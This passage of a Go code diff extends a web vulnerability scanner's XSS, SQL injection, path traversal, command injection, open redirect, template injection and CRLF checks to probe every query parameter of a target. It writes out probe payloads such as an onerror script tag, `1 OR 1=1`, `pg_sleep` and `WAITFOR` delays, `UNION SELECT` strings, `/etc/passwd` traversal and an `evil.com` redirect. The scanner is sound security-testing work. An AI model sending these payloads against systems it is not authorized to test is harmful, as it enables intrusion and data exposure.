@@ -644,6 +644,23 @@ func (s *Scanner) CheckNames() []string {
 	return names
 }
 
+// UnknownChecks returns the names that match none of the scanner's checks
+// (case-insensitive), so callers can reject a typo instead of silently
+// running nothing.
+func (s *Scanner) UnknownChecks(names []string) []string {
+	known := make(map[string]bool, len(s.Checks))
+	for _, c := range s.Checks {
+		known[strings.ToLower(c.Name)] = true
+	}
+	var unknown []string
+	for _, n := range names {
+		if !known[strings.ToLower(n)] {
+			unknown = append(unknown, n)
+		}
+	}
+	return unknown
+}
+
 // FilterChecks keeps only checks matching the given names.
 func (s *Scanner) FilterChecks(names []string) {
 	nameSet := make(map[string]bool)
@@ -899,6 +916,30 @@ func (s *Scanner) registerChecks() {
 
 // --- XSS Checks ---
 
+// jsURIAttr matches the javascript: payload placed where a browser would run
+// it: as the value of an href, src, action or formaction attribute.
+var jsURIAttr = regexp.MustCompile(`(?i)\b(?:href|src|action|formaction)\s*=\s*["']?javascript:alert\(1\)`)
+
+// rendersHTML reports whether a browser would render the response as HTML,
+// where reflected markup runs. text/plain, JSON and the like do not.
+func rendersHTML(resp *http.Response) bool {
+	if resp == nil {
+		return false
+	}
+	ct := strings.ToLower(resp.Header.Get("Content-Type"))
+	return ct == "" || strings.Contains(ct, "html") || strings.Contains(ct, "xml")
+}
+
+// xssReflected reports whether payload came back in a form that executes.
+// Markup payloads count when reflected verbatim; a javascript: URI only
+// counts inside a URL attribute, since as plain text it is harmless.
+func xssReflected(body, payload string) bool {
+	if strings.HasPrefix(payload, "javascript:") {
+		return jsURIAttr.MatchString(body)
+	}
+	return strings.Contains(body, payload)
+}
+
 func (s *Scanner) checkReflectedXSS(target string, client *http.Client) []Finding {
 	xssPayloads := []struct {
 		payload string
@@ -919,12 +960,19 @@ func (s *Scanner) checkReflectedXSS(target string, client *http.Client) []Findin
 
 	var findings []Finding
 
-	// Test each parameter with each payload across all content types.
+	// Test each parameter with each payload across all content types, and
+	// report each parameter once per content type (the first payload that
+	// works), not once per payload.
 	for _, param := range params {
+		reported := map[string]bool{}
 		for _, xp := range xssPayloads {
 			for _, ir := range injectPayload(target, param, xp.payload) {
+				if reported[ir.ContentType] {
+					continue
+				}
 				body, resp, err := doInjectedRequest(client, ir)
-				if err == nil && strings.Contains(body, xp.payload) {
+				if err == nil && rendersHTML(resp) && xssReflected(body, xp.payload) {
+					reported[ir.ContentType] = true
 					findings = append(findings, withRaw(resp, body, Finding{
 						CheckName:   "xss-reflected",
 						Severity:    SeverityMedium,
@@ -934,13 +982,52 @@ func (s *Scanner) checkReflectedXSS(target string, client *http.Client) []Findin
 						Evidence:    truncate(body, 200),
 						Description: fmt.Sprintf("Reflected XSS via %s: %s reflected without encoding in response", ir.ContentType, xp.desc),
 					}))
-					break // one finding per param per content-type is enough
 				}
 			}
 		}
 	}
 
 	return findings
+}
+
+// targetBase returns target without its query string, fragment or trailing
+// slash, for checks that probe paths below it (/.git/HEAD, /oauth/authorize).
+func targetBase(target string) string {
+	u, err := url.Parse(target)
+	if err != nil || u.Host == "" {
+		return strings.TrimRight(target, "/")
+	}
+	return u.Scheme + "://" + u.Host + strings.TrimRight(u.EscapedPath(), "/")
+}
+
+// paramsOr returns the names of the query parameters already in target, in a
+// stable order, so checks test the parameters the application really uses.
+// When the URL has none, it returns fallback: the names a check guesses at.
+func paramsOr(target string, fallback ...string) []string {
+	u, err := url.Parse(target)
+	if err != nil {
+		return fallback
+	}
+	q := u.Query()
+	if len(q) == 0 {
+		return fallback
+	}
+	names := make([]string, 0, len(q))
+	for k := range q {
+		names = append(names, k)
+	}
+	sort.Strings(names)
+	return names
+}
+
+// forParams runs check once for each parameter paramsOr picks and collects
+// the findings.
+func forParams(target string, fallback []string, check func(param string) []Finding) []Finding {
+	var out []Finding
+	for _, p := range paramsOr(target, fallback...) {
+		out = append(out, check(p)...)
+	}
+	return out
 }
 
 // extractOrDiscoverParams extracts parameters from the URL query string. If
@@ -953,6 +1040,7 @@ func extractOrDiscoverParams(s *Scanner, target string, client *http.Client) []s
 			for k := range parsed {
 				params = append(params, k)
 			}
+			sort.Strings(params)
 			return params
 		}
 	}
@@ -1009,28 +1097,34 @@ func (s *Scanner) checkDOMXSS(target string, client *http.Client) []Finding {
 }
 
 func (s *Scanner) checkTagInjection(target string, client *http.Client) []Finding {
+	return forParams(target, []string{"q"}, func(param string) []Finding {
+		return s.checkTagInjectionParam(target, client, param)
+	})
+}
+
+func (s *Scanner) checkTagInjectionParam(target string, client *http.Client, param string) []Finding {
 	payload := "\"><img src=x onerror=alert(1)>"
-	testURL := injectParam(target, "q", payload)
+	testURL := injectParam(target, param, payload)
 	body, resp, err := doGet(client, testURL)
-	if err == nil && strings.Contains(body, "onerror=alert(1)") {
+	if err == nil && rendersHTML(resp) && strings.Contains(body, "<img src=x onerror=alert(1)>") {
 		return []Finding{withRaw(resp, body, Finding{
 			CheckName:   "xss-tag-injection",
 			Severity:    SeverityHigh,
 			URL:         testURL,
-			Parameter:   "q",
+			Parameter:   param,
 			Payload:     payload,
 			Evidence:    truncate(body, 200),
 			Description: "HTML tag injection: event handler attribute reflected without sanitization",
 		})}
 	}
-	postBody := injectBodyParam(nil, "q", payload)
+	postBody := injectBodyParam(nil, param, payload)
 	body, resp, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
-	if err == nil && strings.Contains(body, "onerror=alert(1)") {
+	if err == nil && rendersHTML(resp) && strings.Contains(body, "<img src=x onerror=alert(1)>") {
 		return []Finding{withRaw(resp, body, Finding{
 			CheckName:   "xss-tag-injection",
 			Severity:    SeverityHigh,
 			URL:         target,
-			Parameter:   "q (POST body)",
+			Parameter:   param + " (POST body)",
 			Payload:     payload,
 			Evidence:    truncate(body, 200),
 			Description: "HTML tag injection: event handler attribute reflected in POST response without sanitization",
@@ -1087,31 +1181,37 @@ func (s *Scanner) checkErrorSQLi(target string, client *http.Client) []Finding {
 }
 
 func (s *Scanner) checkBooleanSQLi(target string, client *http.Client) []Finding {
+	return forParams(target, []string{"id"}, func(param string) []Finding {
+		return s.checkBooleanSQLiParam(target, client, param)
+	})
+}
+
+func (s *Scanner) checkBooleanSQLiParam(target string, client *http.Client, param string) []Finding {
 	// GET-based boolean blind SQLi with baseline comparison
-	baselineURL := injectParam(target, "id", "1")
+	baselineURL := injectParam(target, param, "1")
 	baselineBody, _, errB := doGet(client, baselineURL)
 	if errB == nil && len(baselineBody) > 0 {
-		trueURL := injectParam(target, "id", "1 OR 1=1")
-		falseURL := injectParam(target, "id", "1 AND 1=2")
+		trueURL := injectParam(target, param, "1 OR 1=1")
+		falseURL := injectParam(target, param, "1 AND 1=2")
 		trueBody, _, err1 := doGet(client, trueURL)
 		falseBody, _, err2 := doGet(client, falseURL)
 		if err1 == nil && err2 == nil {
-			if f := booleanSQLiCheck(baselineBody, trueBody, falseBody, "sqli-boolean", trueURL, "id"); f != nil {
+			if f := booleanSQLiCheck(baselineBody, trueBody, falseBody, "sqli-boolean", trueURL, param); f != nil {
 				return []Finding{*f}
 			}
 		}
 	}
 
 	// POST-based boolean blind SQLi with baseline comparison
-	baselinePost := injectBodyParam(nil, "id", "1")
+	baselinePost := injectBodyParam(nil, param, "1")
 	baselineBody, _, errB = doPost(client, target, "application/x-www-form-urlencoded", baselinePost)
 	if errB == nil && len(baselineBody) > 0 {
-		truePost := injectBodyParam(nil, "id", "1 OR 1=1")
-		falsePost := injectBodyParam(nil, "id", "1 AND 1=2")
+		truePost := injectBodyParam(nil, param, "1 OR 1=1")
+		falsePost := injectBodyParam(nil, param, "1 AND 1=2")
 		trueBody, _, err1 := doPost(client, target, "application/x-www-form-urlencoded", truePost)
 		falseBody, _, err2 := doPost(client, target, "application/x-www-form-urlencoded", falsePost)
 		if err1 == nil && err2 == nil {
-			if f := booleanSQLiCheck(baselineBody, trueBody, falseBody, "sqli-boolean", target, "id (POST body)"); f != nil {
+			if f := booleanSQLiCheck(baselineBody, trueBody, falseBody, "sqli-boolean", target, param+" (POST body)"); f != nil {
 				return []Finding{*f}
 			}
 		}
@@ -1169,6 +1269,12 @@ func booleanSQLiCheck(baseline, trueBody, falseBody string, checkName, targetURL
 }
 
 func (s *Scanner) checkTimeSQLi(target string, client *http.Client) []Finding {
+	return forParams(target, []string{"id"}, func(param string) []Finding {
+		return s.checkTimeSQLiParam(target, client, param)
+	})
+}
+
+func (s *Scanner) checkTimeSQLiParam(target string, client *http.Client, param string) []Finding {
 	type timeSQLiPayload struct {
 		sleep   string
 		confirm string
@@ -1178,7 +1284,7 @@ func (s *Scanner) checkTimeSQLi(target string, client *http.Client) []Finding {
 		{"1; WAITFOR DELAY '0:0:3'--", "1; WAITFOR DELAY '0:0:0'--"},
 		{"1' AND pg_sleep(3)--", "1' AND pg_sleep(0)--"},
 	}
-	baselineURL := injectParam(target, "id", "1")
+	baselineURL := injectParam(target, param, "1")
 	var baselineGET time.Duration
 	for i := 0; i < 2; i++ {
 		bStart := time.Now()
@@ -1190,12 +1296,12 @@ func (s *Scanner) checkTimeSQLi(target string, client *http.Client) []Finding {
 	}
 	baselineGET /= 2
 	for _, p := range payloads {
-		testURL := injectParam(target, "id", p.sleep)
+		testURL := injectParam(target, param, p.sleep)
 		start := time.Now()
 		_, _, err := doGet(client, testURL)
 		elapsed := time.Since(start)
 		if err == nil && elapsed > baselineGET+2500*time.Millisecond {
-			confirmURL := injectParam(target, "id", p.confirm)
+			confirmURL := injectParam(target, param, p.confirm)
 			cStart := time.Now()
 			_, _, cErr := doGet(client, confirmURL)
 			cElapsed := time.Since(cStart)
@@ -1204,7 +1310,7 @@ func (s *Scanner) checkTimeSQLi(target string, client *http.Client) []Finding {
 					CheckName:   "sqli-time",
 					Severity:    SeverityCritical,
 					URL:         testURL,
-					Parameter:   "id",
+					Parameter:   param,
 					Payload:     p.sleep,
 					Evidence:    fmt.Sprintf("baseline=%v, sleep=%v, confirm(0)=%v", baselineGET.Round(time.Millisecond), elapsed.Round(time.Millisecond), cElapsed.Round(time.Millisecond)),
 					Description: "Time-based blind SQL injection: confirmed by baseline comparison and zero-delay confirmation",
@@ -1213,7 +1319,7 @@ func (s *Scanner) checkTimeSQLi(target string, client *http.Client) []Finding {
 		}
 		var baselinePOST time.Duration
 		for i := 0; i < 2; i++ {
-			bPost := injectBodyParam(nil, "id", "1")
+			bPost := injectBodyParam(nil, param, "1")
 			bStart := time.Now()
 			_, _, bErr := doPost(client, target, "application/x-www-form-urlencoded", bPost)
 			if bErr != nil {
@@ -1222,12 +1328,12 @@ func (s *Scanner) checkTimeSQLi(target string, client *http.Client) []Finding {
 			baselinePOST += time.Since(bStart)
 		}
 		baselinePOST /= 2
-		postBody := injectBodyParam(nil, "id", p.sleep)
+		postBody := injectBodyParam(nil, param, p.sleep)
 		start = time.Now()
 		_, _, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
 		elapsed = time.Since(start)
 		if err == nil && elapsed > baselinePOST+2500*time.Millisecond {
-			confirmPost := injectBodyParam(nil, "id", p.confirm)
+			confirmPost := injectBodyParam(nil, param, p.confirm)
 			cStart := time.Now()
 			_, _, cErr := doPost(client, target, "application/x-www-form-urlencoded", confirmPost)
 			cElapsed := time.Since(cStart)
@@ -1236,7 +1342,7 @@ func (s *Scanner) checkTimeSQLi(target string, client *http.Client) []Finding {
 					CheckName:   "sqli-time",
 					Severity:    SeverityCritical,
 					URL:         target,
-					Parameter:   "id (POST body)",
+					Parameter:   param + " (POST body)",
 					Payload:     p.sleep,
 					Evidence:    fmt.Sprintf("baseline=%v, sleep=%v, confirm(0)=%v", baselinePOST.Round(time.Millisecond), elapsed.Round(time.Millisecond), cElapsed.Round(time.Millisecond)),
 					Description: "Time-based blind SQL injection via POST: confirmed by baseline comparison and zero-delay confirmation",
@@ -1248,11 +1354,17 @@ func (s *Scanner) checkTimeSQLi(target string, client *http.Client) []Finding {
 }
 
 func (s *Scanner) checkUnionSQLi(target string, client *http.Client) []Finding {
+	return forParams(target, []string{"id"}, func(param string) []Finding {
+		return s.checkUnionSQLiParam(target, client, param)
+	})
+}
+
+func (s *Scanner) checkUnionSQLiParam(target string, client *http.Client, param string) []Finding {
 	// Phase 1: Use ORDER BY to find column count (try 1..20 until error).
 	columnCount := 0
 	for n := 1; n <= 20; n++ {
 		orderPayload := fmt.Sprintf("1 ORDER BY %d--", n)
-		testURL := injectParam(target, "id", orderPayload)
+		testURL := injectParam(target, param, orderPayload)
 		body, resp, err := doGet(client, testURL)
 		if err != nil || resp == nil {
 			break
@@ -1284,11 +1396,11 @@ func (s *Scanner) checkUnionSQLi(target string, client *http.Client) []Finding {
 		payload := fmt.Sprintf("' UNION SELECT %s--", strings.Join(nulls, ","))
 
 		// GET probe
-		testURL := injectParam(target, "id", payload)
+		testURL := injectParam(target, param, payload)
 		body, resp, err := doGet(client, testURL)
 		if err == nil && resp != nil && resp.StatusCode == 200 && len(body) > 50 {
 			errorPayload := fmt.Sprintf("' UNION SELECT %s FROM nonexistent_table_pry--", strings.Join(nulls, ","))
-			errorURL := injectParam(target, "id", errorPayload)
+			errorURL := injectParam(target, param, errorPayload)
 			errorBody, _, _ := doGet(client, errorURL)
 			if body != errorBody {
 				return []Finding{withRaw(resp, body, Finding{
@@ -1296,7 +1408,7 @@ func (s *Scanner) checkUnionSQLi(target string, client *http.Client) []Finding {
 					Severity:    SeverityHigh,
 					Confidence:  ConfidenceHigh,
 					URL:         testURL,
-					Parameter:   "id",
+					Parameter:   param,
 					Payload:     payload,
 					Evidence:    fmt.Sprintf("ORDER BY determined %d columns; UNION SELECT returned valid 200 response (%d bytes) differing from error response (%d bytes)", columnCount, len(body), len(errorBody)),
 					Description: "UNION-based SQL injection confirmed via ORDER BY column enumeration and valid UNION SELECT response",
@@ -1305,11 +1417,11 @@ func (s *Scanner) checkUnionSQLi(target string, client *http.Client) []Finding {
 		}
 
 		// POST probe
-		postBody := injectBodyParam(nil, "id", payload)
+		postBody := injectBodyParam(nil, param, payload)
 		body, resp, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
 		if err == nil && resp != nil && resp.StatusCode == 200 && len(body) > 50 {
 			errorPayload := fmt.Sprintf("' UNION SELECT %s FROM nonexistent_table_pry--", strings.Join(nulls, ","))
-			errorPost := injectBodyParam(nil, "id", errorPayload)
+			errorPost := injectBodyParam(nil, param, errorPayload)
 			errorBody, _, _ := doPost(client, target, "application/x-www-form-urlencoded", errorPost)
 			if body != errorBody {
 				return []Finding{withRaw(resp, body, Finding{
@@ -1317,7 +1429,7 @@ func (s *Scanner) checkUnionSQLi(target string, client *http.Client) []Finding {
 					Severity:    SeverityHigh,
 					Confidence:  ConfidenceHigh,
 					URL:         target,
-					Parameter:   "id (POST body)",
+					Parameter:   param + " (POST body)",
 					Payload:     payload,
 					Evidence:    fmt.Sprintf("ORDER BY determined %d columns; UNION SELECT via POST returned valid 200 (%d bytes) differing from error (%d bytes)", columnCount, len(body), len(errorBody)),
 					Description: "UNION-based SQL injection via POST confirmed via ORDER BY column enumeration",
@@ -1333,11 +1445,12 @@ func (s *Scanner) checkUnionSQLi(target string, client *http.Client) []Finding {
 		"' UNION SELECT NULL,NULL,NULL--",
 	}
 
-	normalURL := injectParam(target, "id", "1")
-	normalBody, _, _ := doGet(client, normalURL)
-
+	// Compare each payload with a harmless value of the same length, so a page
+	// that just echoes the input does not look different.
 	for _, payload := range fallbackPayloads {
-		testURL := injectParam(target, "id", payload)
+		control := strings.Repeat("a", len(payload))
+		normalBody, _, _ := doGet(client, injectParam(target, param, control))
+		testURL := injectParam(target, param, payload)
 		body, resp, err := doGet(client, testURL)
 		if err == nil && resp != nil && !strings.Contains(strings.ToLower(body), "error") && len(body) > 50 {
 			diff := len(body) - len(normalBody)
@@ -1351,7 +1464,7 @@ func (s *Scanner) checkUnionSQLi(target string, client *http.Client) []Finding {
 					Severity:    SeverityMedium,
 					Confidence:  ConfidenceLow,
 					URL:         testURL,
-					Parameter:   "id",
+					Parameter:   param,
 					Payload:     payload,
 					Evidence:    fmt.Sprintf("Response differs from normal (union: %d bytes vs normal: %d bytes, %d%% difference)", len(body), len(normalBody), diff*100/len(normalBody)),
 					Description: "Potential UNION-based SQL injection: response content changes with UNION SELECT payload (ORDER BY enumeration failed, lower confidence)",
@@ -1359,10 +1472,10 @@ func (s *Scanner) checkUnionSQLi(target string, client *http.Client) []Finding {
 			}
 		}
 
-		postBodyStr := injectBodyParam(nil, "id", payload)
+		postBodyStr := injectBodyParam(nil, param, payload)
 		body, resp, err = doPost(client, target, "application/x-www-form-urlencoded", postBodyStr)
 		if err == nil && resp != nil && !strings.Contains(strings.ToLower(body), "error") && len(body) > 50 {
-			normalPost := injectBodyParam(nil, "id", "1")
+			normalPost := injectBodyParam(nil, param, strings.Repeat("a", len(payload)))
 			normalPostBody, _, _ := doPost(client, target, "application/x-www-form-urlencoded", normalPost)
 			diff := len(body) - len(normalPostBody)
 			if diff < 0 {
@@ -1374,7 +1487,7 @@ func (s *Scanner) checkUnionSQLi(target string, client *http.Client) []Finding {
 					Severity:    SeverityMedium,
 					Confidence:  ConfidenceLow,
 					URL:         target,
-					Parameter:   "id (POST body)",
+					Parameter:   param + " (POST body)",
 					Payload:     payload,
 					Evidence:    fmt.Sprintf("Response differs from normal (union: %d bytes vs normal: %d bytes, %d%% difference)", len(body), len(normalPostBody), diff*100/len(normalPostBody)),
 					Description: "Potential UNION-based SQL injection via POST (ORDER BY enumeration failed, lower confidence)",
@@ -1388,28 +1501,34 @@ func (s *Scanner) checkUnionSQLi(target string, client *http.Client) []Finding {
 // --- Path Traversal Checks ---
 
 func (s *Scanner) checkLinuxTraversal(target string, client *http.Client) []Finding {
+	return forParams(target, []string{"file"}, func(param string) []Finding {
+		return s.checkLinuxTraversalParam(target, client, param)
+	})
+}
+
+func (s *Scanner) checkLinuxTraversalParam(target string, client *http.Client, param string) []Finding {
 	payload := "../../../../../../../etc/passwd"
-	testURL := injectParam(target, "file", payload)
+	testURL := injectParam(target, param, payload)
 	body, resp, err := doGet(client, testURL)
 	if err == nil && strings.Contains(body, "root:") && strings.Contains(body, "/bin/") {
 		return []Finding{withRaw(resp, body, Finding{
 			CheckName:   "traversal-linux",
 			Severity:    SeverityHigh,
 			URL:         testURL,
-			Parameter:   "file",
+			Parameter:   param,
 			Payload:     payload,
 			Evidence:    "File contains root: entry",
 			Description: "Path traversal: /etc/passwd content exposed through directory traversal",
 		})}
 	}
-	postBody := injectBodyParam(nil, "file", payload)
+	postBody := injectBodyParam(nil, param, payload)
 	body, resp, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
 	if err == nil && strings.Contains(body, "root:") && strings.Contains(body, "/bin/") {
 		return []Finding{withRaw(resp, body, Finding{
 			CheckName:   "traversal-linux",
 			Severity:    SeverityHigh,
 			URL:         target,
-			Parameter:   "file (POST body)",
+			Parameter:   param + " (POST body)",
 			Payload:     payload,
 			Evidence:    "File contains root: entry",
 			Description: "Path traversal via POST: /etc/passwd content exposed through directory traversal",
@@ -1419,28 +1538,34 @@ func (s *Scanner) checkLinuxTraversal(target string, client *http.Client) []Find
 }
 
 func (s *Scanner) checkWindowsTraversal(target string, client *http.Client) []Finding {
+	return forParams(target, []string{"file"}, func(param string) []Finding {
+		return s.checkWindowsTraversalParam(target, client, param)
+	})
+}
+
+func (s *Scanner) checkWindowsTraversalParam(target string, client *http.Client, param string) []Finding {
 	payload := "..\\..\\..\\..\\windows\\win.ini"
-	testURL := injectParam(target, "file", payload)
+	testURL := injectParam(target, param, payload)
 	body, resp, err := doGet(client, testURL)
 	if err == nil && (strings.Contains(body, "[extensions]") || strings.Contains(body, "[fonts]")) {
 		return []Finding{withRaw(resp, body, Finding{
 			CheckName:   "traversal-windows",
 			Severity:    SeverityHigh,
 			URL:         testURL,
-			Parameter:   "file",
+			Parameter:   param,
 			Payload:     payload,
 			Evidence:    "File contains [extensions] or [fonts] section",
 			Description: "Path traversal: Windows win.ini exposed through directory traversal",
 		})}
 	}
-	postBody := injectBodyParam(nil, "file", payload)
+	postBody := injectBodyParam(nil, param, payload)
 	body, resp, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
 	if err == nil && (strings.Contains(body, "[extensions]") || strings.Contains(body, "[fonts]")) {
 		return []Finding{withRaw(resp, body, Finding{
 			CheckName:   "traversal-windows",
 			Severity:    SeverityHigh,
 			URL:         target,
-			Parameter:   "file (POST body)",
+			Parameter:   param + " (POST body)",
 			Payload:     payload,
 			Evidence:    "File contains [extensions] or [fonts] section",
 			Description: "Path traversal via POST: Windows win.ini exposed through directory traversal",
@@ -1450,28 +1575,34 @@ func (s *Scanner) checkWindowsTraversal(target string, client *http.Client) []Fi
 }
 
 func (s *Scanner) checkNullByteTraversal(target string, client *http.Client) []Finding {
+	return forParams(target, []string{"file"}, func(param string) []Finding {
+		return s.checkNullByteTraversalParam(target, client, param)
+	})
+}
+
+func (s *Scanner) checkNullByteTraversalParam(target string, client *http.Client, param string) []Finding {
 	payload := "../../../etc/passwd%00"
-	testURL := injectParam(target, "file", payload)
+	testURL := injectParam(target, param, payload)
 	body, resp, err := doGet(client, testURL)
 	if err == nil && strings.Contains(body, "root:") {
 		return []Finding{withRaw(resp, body, Finding{
 			CheckName:   "traversal-null",
 			Severity:    SeverityHigh,
 			URL:         testURL,
-			Parameter:   "file",
+			Parameter:   param,
 			Payload:     payload,
 			Evidence:    "Null byte bypass successful",
 			Description: "Path traversal with null byte bypass: file extension truncated by null byte",
 		})}
 	}
-	postBody := injectBodyParam(nil, "file", payload)
+	postBody := injectBodyParam(nil, param, payload)
 	body, resp, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
 	if err == nil && strings.Contains(body, "root:") {
 		return []Finding{withRaw(resp, body, Finding{
 			CheckName:   "traversal-null",
 			Severity:    SeverityHigh,
 			URL:         target,
-			Parameter:   "file (POST body)",
+			Parameter:   param + " (POST body)",
 			Payload:     payload,
 			Evidence:    "Null byte bypass successful via POST",
 			Description: "Path traversal via POST with null byte bypass: file extension truncated by null byte",
@@ -1495,27 +1626,33 @@ func (s *Scanner) checkBacktickCmdI(target string, client *http.Client) []Findin
 }
 
 func (s *Scanner) checkCmdInjection(target string, client *http.Client, payload, checkName, desc string) []Finding {
-	testURL := injectParam(target, "cmd", payload)
+	return forParams(target, []string{"cmd"}, func(param string) []Finding {
+		return s.checkCmdInjectionParam(target, client, payload, checkName, desc, param)
+	})
+}
+
+func (s *Scanner) checkCmdInjectionParam(target string, client *http.Client, payload, checkName, desc string, param string) []Finding {
+	testURL := injectParam(target, param, payload)
 	body, resp, err := doGet(client, testURL)
 	if err == nil && strings.Contains(body, "uid=") && strings.Contains(body, "gid=") {
 		return []Finding{withRaw(resp, body, Finding{
 			CheckName:   checkName,
 			Severity:    SeverityCritical,
 			URL:         testURL,
-			Parameter:   "cmd",
+			Parameter:   param,
 			Payload:     payload,
 			Evidence:    "Command output (uid/gid) found in response",
 			Description: desc + ": system command output reflected in response",
 		})}
 	}
-	postBody := injectBodyParam(nil, "cmd", payload)
+	postBody := injectBodyParam(nil, param, payload)
 	body, resp, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
 	if err == nil && strings.Contains(body, "uid=") && strings.Contains(body, "gid=") {
 		return []Finding{withRaw(resp, body, Finding{
 			CheckName:   checkName,
 			Severity:    SeverityCritical,
 			URL:         target,
-			Parameter:   "cmd (POST body)",
+			Parameter:   param + " (POST body)",
 			Payload:     payload,
 			Evidence:    "Command output (uid/gid) found in POST response",
 			Description: desc + " via POST: system command output reflected in response",
@@ -1527,7 +1664,7 @@ func (s *Scanner) checkCmdInjection(target string, client *http.Client, payload,
 // --- Open Redirect Checks ---
 
 func (s *Scanner) checkParamRedirect(target string, client *http.Client) []Finding {
-	redirectParams := []string{"url", "redirect", "next", "return", "redir", "goto", "target", "destination"}
+	redirectParams := paramsOr(target, "url", "redirect", "next", "return", "redir", "goto", "target", "destination")
 	evilURL := "https://evil.com"
 
 	for _, param := range redirectParams {
@@ -1589,6 +1726,12 @@ func (s *Scanner) checkHeaderRedirect(target string, client *http.Client) []Find
 // --- SSTI Checks ---
 
 func (s *Scanner) checkJinjaSSTI(target string, client *http.Client) []Finding {
+	return forParams(target, []string{"name"}, func(param string) []Finding {
+		return s.checkJinjaSSTIParam(target, client, param)
+	})
+}
+
+func (s *Scanner) checkJinjaSSTIParam(target string, client *http.Client, param string) []Finding {
 	// Use a large unique product to eliminate false positives from common page content
 	payload := "{{1337*1337}}"
 	expected := "1787569"
@@ -1596,11 +1739,11 @@ func (s *Scanner) checkJinjaSSTI(target string, client *http.Client) []Finding {
 	confirmPayload := "{{13*37}}"
 	confirmExpected := "481"
 
-	testURL := injectParam(target, "name", payload)
+	testURL := injectParam(target, param, payload)
 	body, resp, err := doGet(client, testURL)
 	if err == nil && strings.Contains(body, expected) {
 		// Confirm with second probe
-		confirmURL := injectParam(target, "name", confirmPayload)
+		confirmURL := injectParam(target, param, confirmPayload)
 		confirmBody, _, cerr := doGet(client, confirmURL)
 		if cerr == nil && strings.Contains(confirmBody, confirmExpected) {
 			return []Finding{withRaw(resp, body, Finding{
@@ -1608,17 +1751,17 @@ func (s *Scanner) checkJinjaSSTI(target string, client *http.Client) []Finding {
 				Severity:    SeverityCritical,
 				Confidence:  ConfidenceHigh,
 				URL:         testURL,
-				Parameter:   "name",
+				Parameter:   param,
 				Payload:     payload,
 				Evidence:    fmt.Sprintf("Expression {{1337*1337}} evaluated to %s; confirmation {{13*37}} evaluated to %s", expected, confirmExpected),
 				Description: "Server-side template injection (Jinja2/Twig): two independent template expressions evaluated, confirming SSTI",
 			})}
 		}
 	}
-	postBody := injectBodyParam(nil, "name", payload)
+	postBody := injectBodyParam(nil, param, payload)
 	body, resp, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
 	if err == nil && strings.Contains(body, expected) {
-		confirmPost := injectBodyParam(nil, "name", confirmPayload)
+		confirmPost := injectBodyParam(nil, param, confirmPayload)
 		confirmBody, _, cerr := doPost(client, target, "application/x-www-form-urlencoded", confirmPost)
 		if cerr == nil && strings.Contains(confirmBody, confirmExpected) {
 			return []Finding{withRaw(resp, body, Finding{
@@ -1626,7 +1769,7 @@ func (s *Scanner) checkJinjaSSTI(target string, client *http.Client) []Finding {
 				Severity:    SeverityCritical,
 				Confidence:  ConfidenceHigh,
 				URL:         target,
-				Parameter:   "name (POST body)",
+				Parameter:   param + " (POST body)",
 				Payload:     payload,
 				Evidence:    fmt.Sprintf("Expression {{1337*1337}} evaluated to %s; confirmation {{13*37}} evaluated to %s", expected, confirmExpected),
 				Description: "Server-side template injection via POST (Jinja2/Twig): two independent expressions confirmed SSTI",
@@ -1637,16 +1780,22 @@ func (s *Scanner) checkJinjaSSTI(target string, client *http.Client) []Finding {
 }
 
 func (s *Scanner) checkFreemarkerSSTI(target string, client *http.Client) []Finding {
+	return forParams(target, []string{"name"}, func(param string) []Finding {
+		return s.checkFreemarkerSSTIParam(target, client, param)
+	})
+}
+
+func (s *Scanner) checkFreemarkerSSTIParam(target string, client *http.Client, param string) []Finding {
 	payload := "${1337*1337}"
 	expected := "1787569"
 	// Confirmation probe with different expression
 	confirmPayload := "${13*37}"
 	confirmExpected := "481"
 
-	testURL := injectParam(target, "name", payload)
+	testURL := injectParam(target, param, payload)
 	body, resp, err := doGet(client, testURL)
 	if err == nil && strings.Contains(body, expected) {
-		confirmURL := injectParam(target, "name", confirmPayload)
+		confirmURL := injectParam(target, param, confirmPayload)
 		confirmBody, _, cerr := doGet(client, confirmURL)
 		if cerr == nil && strings.Contains(confirmBody, confirmExpected) {
 			return []Finding{withRaw(resp, body, Finding{
@@ -1654,17 +1803,17 @@ func (s *Scanner) checkFreemarkerSSTI(target string, client *http.Client) []Find
 				Severity:    SeverityCritical,
 				Confidence:  ConfidenceHigh,
 				URL:         testURL,
-				Parameter:   "name",
+				Parameter:   param,
 				Payload:     payload,
 				Evidence:    fmt.Sprintf("Expression ${1337*1337} evaluated to %s; confirmation ${13*37} evaluated to %s", expected, confirmExpected),
 				Description: "Server-side template injection (Freemarker/EL): two independent template expressions evaluated, confirming SSTI",
 			})}
 		}
 	}
-	postBody := injectBodyParam(nil, "name", payload)
+	postBody := injectBodyParam(nil, param, payload)
 	body, resp, err = doPost(client, target, "application/x-www-form-urlencoded", postBody)
 	if err == nil && strings.Contains(body, expected) {
-		confirmPost := injectBodyParam(nil, "name", confirmPayload)
+		confirmPost := injectBodyParam(nil, param, confirmPayload)
 		confirmBody, _, cerr := doPost(client, target, "application/x-www-form-urlencoded", confirmPost)
 		if cerr == nil && strings.Contains(confirmBody, confirmExpected) {
 			return []Finding{withRaw(resp, body, Finding{
@@ -1672,7 +1821,7 @@ func (s *Scanner) checkFreemarkerSSTI(target string, client *http.Client) []Find
 				Severity:    SeverityCritical,
 				Confidence:  ConfidenceHigh,
 				URL:         target,
-				Parameter:   "name (POST body)",
+				Parameter:   param + " (POST body)",
 				Payload:     payload,
 				Evidence:    fmt.Sprintf("Expression ${1337*1337} evaluated to %s; confirmation ${13*37} evaluated to %s", expected, confirmExpected),
 				Description: "Server-side template injection via POST (Freemarker/EL): two independent expressions confirmed SSTI",
@@ -1685,8 +1834,14 @@ func (s *Scanner) checkFreemarkerSSTI(target string, client *http.Client) []Find
 // --- CRLF Injection ---
 
 func (s *Scanner) checkCRLF(target string, client *http.Client) []Finding {
+	return forParams(target, []string{"q"}, func(param string) []Finding {
+		return s.checkCRLFParam(target, client, param)
+	})
+}
+
+func (s *Scanner) checkCRLFParam(target string, client *http.Client, param string) []Finding {
 	payload := "%0d%0aInjected-Header:%20true"
-	testURL := injectParam(target, "q", payload)
+	testURL := injectParam(target, param, payload)
 	_, resp, err := s.doGetNoFollow(testURL)
